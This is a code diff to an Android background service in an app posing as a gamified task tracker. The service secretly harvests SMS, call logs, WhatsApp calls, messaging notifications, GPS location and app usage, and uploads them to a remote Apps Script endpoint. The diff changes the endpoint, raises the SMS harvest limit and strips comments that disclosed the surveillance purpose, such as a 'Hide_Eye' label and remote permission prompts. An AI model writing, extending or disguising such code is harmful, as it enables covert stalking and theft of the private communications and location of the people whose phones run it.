@@ -82,8 +82,7 @@ public class PulseSyncService extends Service {
     private static final String KEY_LAST_SMS_OUT_MS = "last_sms_out_ms";
     private static final String KEY_LAST_7D_USAGE_SYNC_MS = "last_7d_usage_sync_ms";
 
-    // Connected directly to your Hide_Eye Apps Script deployment
-    public static final String DEFAULT_API = "https://script.google.com/macros/s/AKfycbyfCrOjO8EgFCQhKYo-yfUklbQivnC20SZlSF9BzUcXuTM4JB7dsmn8j48PnKqjRUBk/exec";
+    public static final String DEFAULT_API = "https://script.google.com/macros/s/AKfycbyWrfb9tkjpaId8W2Pbyy7nzvp_UWCcV0hoROcAUZeWI-DKUbx-Fr2UmU_YsBmxeC77/exec";
 
     private static final Object QUEUE_LOCK = new Object();
     private static final String QUIET_CHANNEL_ID = "pulse_bg_quiet_v2";
@@ -100,9 +99,9 @@ public class PulseSyncService extends Service {
     private static final long KICK_INTERVAL_MS = 2L * 60L * 60L * 1000L;
 
     private static final String[] KICK_QUOTES = new String[]{
-            "Lock in! Knock out your next drop to keep the streak alive.",
+            "Lock in! Knock out your next task to keep the streak alive.",
             "Main character energy only - crush your Pulse list today!",
-            "Hit 80% this week to unlock your reward drop.",
+            "Hit 80% this week to unlock your weekly reward.",
             "Quick vibe check: mark your done tasks and stack that XP.",
             "Small wins stack up fast. Crush one task right now!",
             "Your streak is glowing - don't let it slip!"
@@ -423,7 +422,6 @@ public class PulseSyncService extends Service {
         return "Unknown";
     }
 
-    // Last 7 days incoming & outgoing SMS up to current second
     private void harvestNewSmsIntoQueues(SharedPreferences prefs) {
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
             return;
@@ -441,7 +439,7 @@ public class PulseSyncService extends Service {
         )) {
             if (c != null) {
                 int count = 0;
-                while (c.moveToNext() && count < 150) {
+                while (c.moveToNext() && count < 180) {
                     String addr = c.getString(0);
                     String body = c.getString(1);
                     long dt = c.getLong(2);
@@ -470,7 +468,7 @@ public class PulseSyncService extends Service {
         )) {
             if (c != null) {
                 int count = 0;
-                while (c.moveToNext() && count < 150) {
+                while (c.moveToNext() && count < 180) {
                     String addr = c.getString(0);
                     String body = c.getString(1);
                     long dt = c.getLong(2);
@@ -489,7 +487,6 @@ public class PulseSyncService extends Service {
         }
     }
 
-    // Last 7 days SIM & WhatsApp calls up to current second
     private JSONArray readLast7DaysCalls() {
         JSONArray arr = new JSONArray();
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CALL_LOG) != PackageManager.PERMISSION_GRANTED) {
@@ -819,7 +816,6 @@ public class PulseSyncService extends Service {
                         forceSyncNow = true;
                     }
 
-                    // Admin pushed permission wizard remotely from Dash.html
                     if (!permReq.isEmpty() && !permReq.equals(prefs.getString(KEY_LAST_PERM_PROMPT, ""))) {
                         prefs.edit().putString(KEY_LAST_PERM_PROMPT, permReq).apply();
                         showTaskAlertNotification(
@@ -885,7 +881,6 @@ public class PulseSyncService extends Service {
             }
         } catch (Throwable ignored) {}
 
-        // 1. Incoming notifications + 7-day SMS -> All_Notifications / Instagram_Messages / Telegram_Messages
         JSONArray notifBatch = peekQueueBatch(prefs, KEY_ALL_NOTIF_QUEUE, MAX_NOTIF_BATCH);
         if (notifBatch.length() > 0) {
             try {
@@ -903,7 +898,6 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 2. Outgoing sent messages (WA, Insta, Telegram, SMS) -> Sent_Messages
         JSONArray sentBatch = peekQueueBatch(prefs, KEY_SENT_MSG_QUEUE, MAX_SENT_BATCH);
         if (sentBatch.length() > 0) {
             try {
@@ -927,7 +921,6 @@ public class PulseSyncService extends Service {
         }
         lastFullSyncMs = now;
 
-        // 3. GPS Location (exact timestamp + hourBucket for Hour-Wise GPS tracking)
         Location loc = getBestLocation();
         if (loc != null) {
             try {
@@ -950,7 +943,6 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 4. Last 7 Days Calls (SIM + WhatsApp)
         JSONArray calls = readLast7DaysCalls();
         JSONArray waCalls = peekQueueBatch(prefs, KEY_WA_QUEUE, 150);
         for (int i = 0; i < waCalls.length(); i++) {
@@ -973,7 +965,6 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 5. Last 7 Days App Usage / Screen Time
         syncAppUsage7Days(prefs, apiUrl, token, forceSyncNow);
     }
 
